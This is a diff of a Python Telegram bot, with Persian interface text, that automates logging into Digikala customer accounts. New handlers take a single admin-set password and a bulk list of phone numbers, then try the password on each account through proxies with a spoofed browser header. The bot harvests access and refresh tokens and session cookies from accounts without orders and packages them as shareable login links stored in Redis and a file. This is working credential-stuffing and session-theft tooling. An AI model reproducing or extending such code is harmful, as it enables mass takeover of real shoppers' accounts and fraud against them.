+        f"وضعیت فعلی: <b>{cur_state}</b>\n\n"
+        "رمز عبور موردنظر را بفرستید (برای پاک کردن رمز، <code>-</code> بفرستید؛ برای لغو <code>/cancel</code>):"
+    )
+    msg = bot.reply_to(message, msg_text, parse_mode="HTML")
+    bot.register_next_step_handler(msg, process_password_input)
+
+
+def process_password_input(message):
+    chat_id = message.chat.id
+    is_admin = message.from_user.id in ADMIN_IDS
+    raw = (message.text or "").strip()
+
+    if raw in ("/cancel", "/start", "/help", "/admin") or raw in MENU_BUTTONS:
+        bot.send_message(chat_id, "↩️ تنظیم رمز عبور لغو شد.", reply_markup=get_main_keyboard(is_admin))
+        return
+
+    if raw == "-":
+        set_user_password(chat_id, "")
+        bot.send_message(chat_id, "🗑 رمز عبور پاک شد.", reply_markup=get_main_keyboard(is_admin))
+        return
+
+    if not raw:
+        bot.send_message(chat_id, "❌ رمز عبور نمی‌تواند خالی باشد.", reply_markup=get_main_keyboard(is_admin))
+        return
+
+    set_user_password(chat_id, raw)
+    try:
+        bot.delete_message(chat_id, message.message_id)
+    except Exception:
+        pass
+    bot.send_message(
+        chat_id,
+        "✅ رمز عبور با موفقیت ذخیره شد (پیام شما برای امنیت حذف شد).",
+        reply_markup=get_main_keyboard(is_admin),
+    )
+
+
+@bot.message_handler(func=lambda m: m.text == BTN_BULK_PHONES)
+def ask_bulk_phones_handler(message):
+    if message.from_user.id not in ADMIN_IDS:
+        return
+    pw = get_user_password(message.chat.id)
+    if not pw:
+        bot.send_message(
+            message.chat.id,
+            "⚠️ ابتدا با دکمه «🔐 تنظیم رمز عبور» رمز عبور را ثبت کنید.",
+            reply_markup=get_main_keyboard(True),
+        )
+        return
+    msg = bot.send_message(
+        message.chat.id,
+        "📋 لیست شماره‌های موبایل را به‌صورت <b>متن</b> یا <b>فایل <code>.txt</code></b> بفرستید (برای لغو <code>/cancel</code>):",
+        parse_mode="HTML",
+    )
+    bot.register_next_step_handler(msg, process_bulk_phones_input)
+
+
+def process_bulk_phones_input(message):
+    chat_id = message.chat.id
+    is_admin = message.from_user.id in ADMIN_IDS
+    raw_text = ""
+
+    if message.document:
+        if message.text and (message.text.startswith("/") or message.text in MENU_BUTTONS):
+            bot.send_message(chat_id, "↩️ عملیات لغو شد.", reply_markup=get_main_keyboard(is_admin))
+            return
+        file_info = bot.get_file(message.document.file_id)
+        raw_text = bot.download_file(file_info.file_path).decode("utf-8", errors="replace")
+    else:
+        raw_text = (message.text or "").strip()
+        if raw_text in ("/cancel", "/start", "/help", "/admin") or raw_text in MENU_BUTTONS:
+            bot.send_message(chat_id, "↩️ عملیات لغو شد.", reply_markup=get_main_keyboard(is_admin))
+            return
+
+    password = get_user_password(chat_id)
+    if not password:
+        bot.send_message(chat_id, "❌ رمز عبور تنظیم نشده است.", reply_markup=get_main_keyboard(is_admin))
+        return
+
+    phones = extract_phone_list(raw_text)
+    if not phones:
+        bot.send_message(chat_id, "❌ هیچ شماره موبایل ۱۱ رقمی معتبری پیدا نشد.", reply_markup=get_main_keyboard(is_admin))
+        return
+
+    proxies = user_proxies.get(chat_id, [])
+    bot.send_message(chat_id, f"⏳ شروع بررسی {len(phones)} شماره با رمز تنظیم‌شده...")
+
+    def _worker():
+        logs = [f"====== [ لاگین دسته‌ای {len(phones)} شماره ] ======"]
+        clean_links = []
+        ordered_cnt = 0
+        failed_items = []
+
+        for idx, ph in enumerate(phones, 1):
+            try:
+                status, info, _ = run_single_password_check(ph, password, proxies, logs)
+                if status == "clean":
+                    clean_links.append(f"{ph} | {info}")
+                    logs.append(f"[{idx}/{len(phones)}] ✅ {ph}: بدون سفارش -> {info}")
+                elif status == "ordered":
+                    ordered_cnt += 1
+                    if redis_client:
+                        try:
+                            redis_client.incr("jet:stats:skipped_ordered")
+                        except Exception:
+                            pass
+                    logs.append(f"[{idx}/{len(phones)}] 🚫 {ph}: {info}")
+                else:
+                    failed_items.append(f"{ph}: {info}")
+                    logs.append(f"[{idx}/{len(phones)}] ❌ {ph}: {info}")
+            except Exception as exc:
+                failed_items.append(f"{ph}: {exc}")
+                logs.append(f"[{idx}/{len(phones)}] ❌ {ph}: خطای غیرمنتظره {exc}")
+            time.sleep(0.5)
+
+        summary = (
+            f"✅ بررسی {len(phones)} شماره تمام شد:\n"
+            f"• سالم و بدون سفارش: <b>{len(clean_links)}</b>\n"
+            f"• دارای سابقه خرید: <b>{ordered_cnt}</b>\n"
+            f"• ناموفق / نیاز به OTP: <b>{len(failed_items)}</b>"
+        )
+        bot.send_message(chat_id, summary, parse_mode="HTML", reply_markup=get_main_keyboard(is_admin))
+        send_final_file(
+            chat_id,
+            "📄 گزارش کامل عملیات دسته‌ای آماده است:",
+            logs,
+            extracted_data={"clean_links": clean_links, "failed": failed_items},
+            is_admin=is_admin,
+        )
+
+    threading.Thread(target=_worker, daemon=True).start()
 
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("adm_"))
@@ -489,6 +1019,31 @@ def admin_callback(call):
                 reply_markup=get_admin_inline_markup(),
                 parse_mode="HTML",
             )
+        return
+
+    if call.data == "adm_set_password":
+        cur_pw = get_user_password(chat_id)
+        cur_state = "✅ تنظیم شده" if cur_pw else "❌ تنظیم نشده"
+        msg = bot.send_message(
+            chat_id,
+            f"🔐 <b>تنظیم رمز عبور:</b>\nوضعیت فعلی: <b>{cur_state}</b>\n\n"
+            "رمز عبور جدید را ارسال کنید (یا برای پاک کردن <code>-</code> بفرستید):",
+            parse_mode="HTML",
+        )
+        bot.register_next_step_handler(msg, process_password_input)
+        return
+
+    if call.data == "adm_bulk_phones":
+        pw = get_user_password(chat_id)
+        if not pw:
+            bot.send_message(chat_id, "⚠️ ابتدا رمز عبور را با گزینه «تنظیم رمز عبور» ثبت کنید.")
+            return
+        msg = bot.send_message(
+            chat_id,
+            "📋 لیست شماره‌های موبایل را به‌صورت <b>متن</b> یا <b>فایل <code>.txt</code></b> بفرستید:",
+            parse_mode="HTML",
+        )
+        bot.register_next_step_handler(msg, process_bulk_phones_input)
         return
 
     if call.data == "adm_export_clean":
@@ -527,14 +1082,14 @@ def admin_callback(call):
                 except Exception:
                     continue
             text_content = "\n".join(lines)
-            file_bytes = io.BytesIO(text_content.encode('utf-8'))
+            file_bytes = io.BytesIO(text_content.encode("utf-8"))
             file_bytes.name = f"Nexus_Clean_Links_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
             bot.send_document(chat_id, file_bytes, caption=f"✅ لیست {len(records)} لینک ورود سالم آماده شد.")
         except Exception as e:
             bot.send_message(chat_id, f"❌ خطای ردیس: {html.escape(str(e))}", parse_mode="HTML")
 
 
-@bot.message_handler(func=lambda m: m.text == "📦 دریافت حساب‌های بدون سفارش")
+@bot.message_handler(func=lambda m: m.text == BTN_CLEAN)
 def get_clean_accounts(message):
     if message.from_user.id not in ADMIN_IDS:
         return
@@ -546,7 +1101,7 @@ def get_clean_accounts(message):
         bot.send_message(chat_id, "❌ هنوز هیچ حساب کاربری بدون سفارشی ثبت نشده است.", reply_markup=get_main_keyboard(True))
 
 
-@bot.message_handler(func=lambda m: m.text == "🌐 تنظیم پروکسی" or m.text == "/proxy")
+@bot.message_handler(func=lambda m: m.text == BTN_PROXY or m.text == "/proxy")
 def setup_proxy(message):
     if message.from_user.id not in ADMIN_IDS:
         return
@@ -559,11 +1114,11 @@ def setup_proxy(message):
     bot.register_next_step_handler(msg, process_proxy_list)
 
 
-@bot.message_handler(content_types=['document'])
+@bot.message_handler(content_types=["document"])
 def handle_docs(message):
     if message.from_user.id not in ADMIN_IDS:
         return
-    if message.document and message.document.file_name and message.document.file_name.endswith('.txt'):
+    if message.document and message.document.file_name and message.document.file_name.endswith(".txt"):
         process_proxy_list(message)
 
 
@@ -571,7 +1126,7 @@ def process_proxy_list(message):
     chat_id = message.chat.id
     is_admin = message.from_user.id in ADMIN_IDS
 
-    if message.text and (message.text.startswith('/') or message.text in MENU_BUTTONS):
+    if message.text and (message.text.startswith("/") or message.text in MENU_BUTTONS):
         bot.send_message(chat_id, "↩️ تنظیم پروکسی لغو شد.", reply_markup=get_main_keyboard(is_admin))
         return
 
@@ -580,7 +1135,7 @@ def process_proxy_list(message):
         if message.document:
             file_info = bot.get_file(message.document.file_id)
             downloaded_file = bot.download_file(file_info.file_path)
-            content = downloaded_file.decode('utf-8', errors='replace').splitlines()
+            content = downloaded_file.decode("utf-8", errors="replace").splitlines()
             for line in content:
                 p = format_proxy(line)
                 if p:
@@ -628,9 +1183,9 @@ def process_phone_step(message):
             logs.append("⚠️ توجه: اتصال مستقیم از سرور خارج ممکن است توسط دیجی‌کالا مسدود شود.")
 
         session.headers.update({
-            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
-            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8',
-            'Accept-Language': 'fa,en-US;q=0.7,en;q=0.3'
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+            "Accept-Language": "fa,en-US;q=0.7,en;q=0.3",
         })
 
         verifier, challenge = generate_pkce()
@@ -653,63 +1208,101 @@ def process_phone_step(message):
             send_final_file(chat_id, "❌ آی‌پی سرور توسط دیجی‌کالا مسدود است (403). حتماً پروکسی ایرانی تنظیم کنید.", logs, is_admin=is_admin)
             return
 
-        soup = BeautifulSoup(res.text, 'html.parser')
-        form = soup.find('form')
+        soup = BeautifulSoup(res.text, "html.parser")
+        form = soup.find("form")
 
         if not form:
             send_final_file(chat_id, "❌ خطا: فرم ورود در سایت یافت نشد.", logs, is_admin=is_admin)
             return
 
-        action_url = form.get('action').replace('&amp;', '&')
+        action_url = form.get("action").replace("&amp;", "&")
         phone_payload = extract_hidden_inputs(form)
         phone_payload.update({"username": phone, "rememberMe": "on"})
         session.headers.update({"Referer": res.url})
         res = session.post(action_url, data=phone_payload, timeout=12)
         logs.append(f"◀️ POST Phone Response | Status: {res.status_code}")
 
-        soup = BeautifulSoup(res.text, 'html.parser')
+        soup = BeautifulSoup(res.text, "html.parser")
+        saved_password = get_user_password(chat_id)
 
-        # سوییچ هوشمند برای اکانت‌های رمزدار
-        if soup.find('input', {'name': 'password'}) or soup.find('input', {'type': 'password'}):
-            logs.append("⚠️ درخواست رمز عبور مشاهده شد. در حال ارسال توکن سوییچ پیامک...")
-            otp_exec_input = soup.find('input', {'id': 'otp-auth-execution'})
-            if otp_exec_input and otp_exec_input.has_attr('value'):
-                exec_val = otp_exec_input['value']
-                form_login = soup.find('form', {'id': 'dk-form-login'})
-                form_action = form_login.get('action') if form_login else action_url
+        if soup.find("input", {"name": "password"}) or soup.find("input", {"type": "password"}):
+            logs.append("⚠️ درخواست رمز عبور مشاهده شد.")
+            if saved_password:
+                form_pw = soup.find("form", {"id": "dk-form-login"}) or soup.find("form")
+                pw_input = soup.find("input", {"name": "password"}) or soup.find("input", {"type": "password"})
+                if form_pw and pw_input and form_pw.get("action"):
+                    pw_action = urllib.parse.urljoin(res.url, form_pw.get("action").replace("&amp;", "&"))
+                    pw_payload = extract_all_form_inputs(form_pw)
+                    pw_payload[pw_input.get("name") or "password"] = saved_password
+                    session.headers.update({"Referer": res.url})
+                    pw_res = session.post(pw_action, data=pw_payload, allow_redirects=False, timeout=12)
+                    logs.append(f"▶️ POST Password | Status: {pw_res.status_code}")
+                    auth_code, curr_res = follow_oidc_redirects_for_code(session, pw_res, logs)
+                    if auth_code:
+                        logs.append("✅ ورود با رمز عبور موفقیت‌آمیز بود.")
+                        finalize_authenticated_session(
+                            chat_id, phone, session, verifier, redirect_uri, auth_code, logs, is_admin=is_admin
+                        )
+                        return
+
+                    if curr_res.status_code == 200:
+                        soup_after_pw = BeautifulSoup(curr_res.text, "html.parser")
+                        if soup_after_pw.find("input", {"name": "password"}) or soup_after_pw.find("input", {"type": "password"}):
+                            err_txt = extract_html_error(curr_res.text)
+                            logs.append(f"❌ ورود با رمز عبور ناموفق بود: {err_txt or 'رمز اشتباه'}")
+                            send_final_file(
+                                chat_id,
+                                f"❌ ورود با رمز عبور ناموفق بود ({err_txt or 'رمز اشتباه'}). با دکمه «🔐 تنظیم رمز عبور» رمز را اصلاح کنید.",
+                                logs,
+                                is_admin=is_admin,
+                            )
+                            return
+                        soup = soup_after_pw
+                        res = curr_res
+
+            otp_exec_input = soup.find("input", {"id": "otp-auth-execution"})
+            if otp_exec_input and otp_exec_input.has_attr("value"):
+                exec_val = otp_exec_input["value"]
+                form_login = soup.find("form", {"id": "dk-form-login"})
+                form_action = form_login.get("action") if form_login else action_url
                 if form_action:
-                    form_action = form_action.replace('&amp;', '&')
+                    form_action = form_action.replace("&amp;", "&")
                     session.headers.update({"Referer": res.url})
                     payload = {"authenticationExecution": exec_val}
                     res = session.post(form_action, data=payload, timeout=12)
                     logs.append(f"◀️ OTP Switch Response | Status: {res.status_code}")
-                    soup = BeautifulSoup(res.text, 'html.parser')
+                    soup = BeautifulSoup(res.text, "html.parser")
             else:
-                logs.append("❌ خطا: فیلد otp-auth-execution پیدا نشد.")
-                send_final_file(chat_id, "❌ ساختار فرم رمز تغییر کرده است.", logs, is_admin=is_admin)
+                logs.append("❌ خطا: رمز عبور تنظیم نشده یا فیلد otp-auth-execution پیدا نشد.")
+                send_final_file(
+                    chat_id,
+                    "❌ اکانت رمز عبور دارد اما رمزی تنظیم نکرده‌اید (با دکمه «🔐 تنظیم رمز عبور» رمز را ثبت کنید).",
+                    logs,
+                    is_admin=is_admin,
+                )
                 return
         else:
             logs.append("⚡ اکانت بدون رمز عبور است. هدایت مستقیم به پیامک.")
 
-        form_otp = soup.find('form')
-        if not form_otp or not soup.find('input', {'name': 'code'}):
-            snippet = res.text[:250].replace('\n', ' ')
+        form_otp = soup.find("form")
+        if not form_otp or not soup.find("input", {"name": "code"}):
+            snippet = res.text[:250].replace("\n", " ")
             logs.append(f"❌ فرم دریافت پیامک یافت نشد:\n{snippet}")
             send_final_file(chat_id, "❌ فرم پیامک باز نشد. پروکسی خود را تغییر دهید.", logs, is_admin=is_admin)
             return
 
-        otp_action_url = form_otp.get('action').replace('&amp;', '&')
+        otp_action_url = form_otp.get("action").replace("&amp;", "&")
         otp_hidden_fields = extract_hidden_inputs(form_otp)
         session.headers.update({"Referer": res.url})
 
         user_data[chat_id] = {
-            'phone': phone,
-            'session': session,
-            'otp_action_url': otp_action_url,
-            'otp_hidden_fields': otp_hidden_fields,
-            'verifier': verifier,
-            'redirect_uri': redirect_uri,
-            'logs': logs
+            "phone": phone,
+            "session": session,
+            "otp_action_url": otp_action_url,
+            "otp_hidden_fields": otp_hidden_fields,
+            "verifier": verifier,
+            "redirect_uri": redirect_uri,
+            "logs": logs,
         }
 
         msg_reply = bot.send_message(chat_id, "✅ پیامک ارسال شد!\n\nلطفاً کد تایید ۵ یا ۶ رقمی را بفرستید (یا /cancel برای لغو):")
@@ -727,7 +1320,7 @@ def process_code_step(message):
     chat_id = message.chat.id
     is_admin = message.from_user.id in ADMIN_IDS
 
-    if message.text and (message.text.startswith('/') or message.text in MENU_BUTTONS):
+    if message.text and (message.text.startswith("/") or message.text in MENU_BUTTONS):
         user_data.pop(chat_id, None)
         bot.send_message(chat_id, "↩️ عملیات ورود لغو شد.", reply_markup=get_main_keyboard(is_admin))
         return
@@ -739,73 +1332,28 @@ def process_code_step(message):
         return
 
     udata = user_data[chat_id]
-    session = udata['session']
-    logs = udata['logs']
-    phone = udata['phone']
+    session = udata["session"]
+    logs = udata["logs"]
+    phone = udata["phone"]
 
     bot.send_message(chat_id, "⏳ در حال بررسی کد و استعلام سابقه خرید...")
     logs.append(f"💬 کد وارد شده: {code}")
 
     try:
-        otp_payload = dict(udata.get('otp_hidden_fields') or {})
+        otp_payload = dict(udata.get("otp_hidden_fields") or {})
         otp_payload["code"] = code
 
-        session.headers.update({"Referer": udata['otp_action_url']})
-        res = session.post(udata['otp_action_url'], data=otp_payload, allow_redirects=False, timeout=12)
+        session.headers.update({"Referer": udata["otp_action_url"]})
+        res = session.post(udata["otp_action_url"], data=otp_payload, allow_redirects=False, timeout=12)
         logs.append(f"▶️ POST OTP Code | Status: {res.status_code}")
 
-        auth_code = None
-        curr_res = res
-
-        # دنبال کردن ریدایرکت‌های HTTP و فرم‌های خودکار JS (مثل auto-submit-form دیجی‌کالا)
-        for hop in range(6):
-            loc = curr_res.headers.get('Location')
-            if loc:
-                logs.append(f"↪️ Redirect #{hop + 1}: {loc[:120]}")
-                auth_code = extract_auth_code_from_url(loc)
-                if auth_code:
-                    break
-                next_url = urllib.parse.urljoin(curr_res.url, loc)
-                curr_res = session.get(next_url, allow_redirects=False, timeout=12)
-                logs.append(f"▶️ Follow Redirect #{hop + 1} | Status: {curr_res.status_code}")
-                continue
-
-            if curr_res.status_code == 200:
-                soup_step = BeautifulSoup(curr_res.text, 'html.parser')
-                auto_form = soup_step.find('form', {'id': 'auto-submit-form'})
-                if not auto_form and '.submit()' in curr_res.text:
-                    auto_form = soup_step.find('form')
-
-                if auto_form and auto_form.get('action'):
-                    auto_action = urllib.parse.urljoin(
-                        curr_res.url,
-                        auto_form.get('action').replace('&amp;', '&')
-                    )
-                    auto_method = (auto_form.get('method') or 'post').lower()
-                    auto_payload = extract_all_form_inputs(auto_form)
-                    session.headers.update({"Referer": curr_res.url})
-                    if auto_method == 'get':
-                        curr_res = session.get(auto_action, params=auto_payload, allow_redirects=False, timeout=12)
-                    else:
-                        curr_res = session.post(auto_action, data=auto_payload, allow_redirects=False, timeout=12)
-                    logs.append(f"↪️ Auto-Submit Form #{hop + 1} ({auto_method.upper()}) | Status: {curr_res.status_code}")
-                    continue
-
-            break
+        auth_code, _ = follow_oidc_redirects_for_code(session, res, logs)
 
         if not auth_code:
-            auth_code = extract_auth_code_from_url(curr_res.url)
-
-        if not auth_code and curr_res.status_code == 200:
-            sso_match = re.search(r'sso-redirect[^"\'\s<>]+', curr_res.text)
-            if sso_match:
-                auth_code = extract_auth_code_from_url(sso_match.group(0))
-
-        if not auth_code:
-            page_err = extract_html_error(curr_res.text)
+            page_err = extract_html_error(res.text)
             if page_err:
                 logs.append(f"❌ پیام صفحه دیجی‌کالا: {page_err}")
-            snippet = curr_res.text[:350].replace('\n', ' ')
+            snippet = res.text[:350].replace("\n", " ")
             logs.append(f"🔎 HTML Snippet: {snippet}")
             err_notice = f" ({page_err})" if page_err else ""
             send_final_file(
@@ -816,140 +1364,9 @@ def process_code_step(message):
             )
             return
 
-        token_data = {
-            "code": auth_code,
-            "grant_type": "authorization_code",
-            "client_id": "digikala-web-public",
-            "redirect_uri": udata['redirect_uri'],
-            "code_verifier": udata['verifier']
-        }
-        res_token = session.post(
-            "https://auth.digikala.com/realms/dk-group/protocol/openid-connect/token",
-            data=token_data,
-            timeout=12,
+        finalize_authenticated_session(
+            chat_id, phone, session, udata["verifier"], udata["redirect_uri"], auth_code, logs, is_admin=is_admin
         )
-        logs.append(f"◀️ Token Exchange | Status: {res_token.status_code}")
-
-        if res_token.status_code != 200:
-            logs.append(f"❌ Token Error Body: {res_token.text[:400]}")
-            send_final_file(chat_id, "❌ خطا در دریافت توکن نهایی از سرور دیجی‌کالا.", logs, is_admin=is_admin)
-            return
-
-        tokens = res_token.json()
-        access_token = tokens.get('access_token')
-        refresh_token = tokens.get('refresh_token')
-
-        session.cookies.set("Digikala:User:Token:v2", access_token, domain=".api.digikala.com", path="/", secure=True)
-        if refresh_token:
-            session.cookies.set("Digikala:User:Refresh:Token:v2", refresh_token, domain=".api.digikala.com", path="/v1/user/", secure=True)
-
-        total_orders, jet_token, jet_refresh = check_purchase_history(session, access_token, logs)
-
-        # حالت ۱: خطا در بررسی سابقه خرید -> ذخیره نمی‌شود
-        if total_orders is None:
-            logs.append("⛔ به دلیل خطا در بررسی سابقه خرید، اکانت ذخیره نشد.")
-            send_final_file(
-                chat_id,
-                "⚠️ ورود انجام شد اما بررسی سابقه خرید با خطا مواجه شد؛ بنابراین برای اطمینان این اکانت ذخیره نشد.",
-                logs,
-                is_admin=is_admin,
-            )
-            return
-
-        # حالت ۲: اکانت دارای سابقه خرید است -> ذخیره نمی‌شود
-        if total_orders > 0:
-            logs.append(f"🚫 اکانت دارای {total_orders} سفارش است -> ذخیره نشد.")
-            if redis_client:
-                try:
-                    redis_client.incr("jet:stats:skipped_ordered")
-                except Exception:
-                    pass
-            send_final_file(
-                chat_id,
-                f"🚫 این اکانت دارای {total_orders} سابقه خرید است و طبق تنظیمات ذخیره نشد.",
-                logs,
-                is_admin=is_admin,
-            )
-            return
-
-        # حالت ۳: اکانت خام است (total_orders == 0) -> ساخت لینک و ذخیره
-        extension_cookies = []
-        for cookie in session.cookies:
-            extension_cookies.append({
-                "domain": cookie.domain,
-                "hostOnly": not cookie.domain.startswith('.'),
-                "httpOnly": 'HttpOnly' in cookie._rest if cookie._rest else False,
-                "name": cookie.name,
-                "path": cookie.path,
-                "sameSite": "lax",
-                "secure": cookie.secure or True,
-                "session": cookie.expires is None,
-                "storeId": "0",
-                "value": cookie.value,
-                "expirationDate": int(time.time()) + (30 * 24 * 60 * 60)
-            })
-
-        # ذخیره توکن جت در origins مطابق ساختار jet_cleaner.py (persist:DKNow)
-        origins = []
-        if jet_token:
-            dknow_user = {"token": jet_token}
-            if jet_refresh:
-                dknow_user["refreshToken"] = jet_refresh
-            origins.append({
-                "origin": "https://www.digikalajet.com",
-                "localStorage": [
-                    {
-                        "name": "persist:DKNow",
-                        "value": json.dumps(
-                            {"user": json.dumps(dknow_user, ensure_ascii=False)},
-                            ensure_ascii=False,
-                        ),
-                    }
-                ],
-            })
-
-        final_json = {"cookies": extension_cookies, "origins": origins}
-        final_json_str = json.dumps(final_json, ensure_ascii=False)
-        session_token = secrets.token_urlsafe(14)
-        generated_link = f"{WEBHOOK_URL}/auth/{session_token}"
-
-        if redis_client:
-            try:
-                pipe = redis_client.pipeline()
-                pipe.setex(f"jet_session:{session_token}", 30 * 24 * 3600, final_json_str)
-                pipe.hset("jet:session_backups", session_token, final_json_str)
-                record = {
-                    "phone": phone,
-                    "token": session_token,
-                    "name": "کاربر دیجی‌کالا",
-                    "created_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-                    "data": final_json,
-                }
-                pipe.hset("jet:bulk_accounts", phone, json.dumps(record, ensure_ascii=False))
-                pipe.incr("jet:stats:created_links")
-                pipe.execute()
-                order_status_text = f"✅ اکانت بدون سفارش (0 خرید) است و ذخیره شد.\n🔗 لینک ورود: {generated_link}"
-            except Exception as e:
-                logs.append(f"❌ خطای ردیس: {e}")
-                order_status_text = "⚠️ اکانت بدون سفارش است اما ذخیره در ردیس با خطا مواجه شد."
-        else:
-            order_status_text = "⚠️ اکانت بدون سفارش است (ردیس متصل نیست)."
-
-        try:
-            with open(CLEAN_ACCOUNTS_FILE, "a", encoding="utf-8") as f:
-                f.write(f"{json.dumps({'phone': phone, 'link': generated_link, 'data': final_json}, ensure_ascii=False)}\n")
-        except Exception:
-            pass
-
-        payload = {
-            "phone": phone,
-            "name": "کاربر دیجی‌کالا",
-            "orders_count": 0,
-            "link": generated_link,
-            "data": final_json,
-        }
-        final_message = f"✅ ورود موفقیت‌آمیز بود!\n\n🛍 {order_status_text}\n\nفایل دیتای کاربر در حال ارسال است..."
-        send_final_file(chat_id, final_message, logs, payload, is_admin=is_admin)
 
     except Exception as e:
         bot.send_message(chat_id, f"❌ خطا در پردازش کد تایید: {str(e)}", reply_markup=get_main_keyboard(is_admin))
@@ -980,8 +1397,8 @@ async def web_secure_gateway(request: web.Request):
     html_blocked = (
         '<html dir="rtl" lang="fa"><meta charset="UTF-8">'
         '<body style="font-family:Tahoma;text-align:center;margin-top:50px;">'
-        '<h3>دسترسی مسدود است</h3><p>لینک فقط در اپلیکیشن باز می‌شود.</p>'
-        '</body></html>'
+        "<h3>دسترسی مسدود است</h3><p>لینک فقط در اپلیکیشن باز می‌شود.</p>"
+        "</body></html>"
     )
     return web.Response(text=html_blocked, content_type="text/html")
 
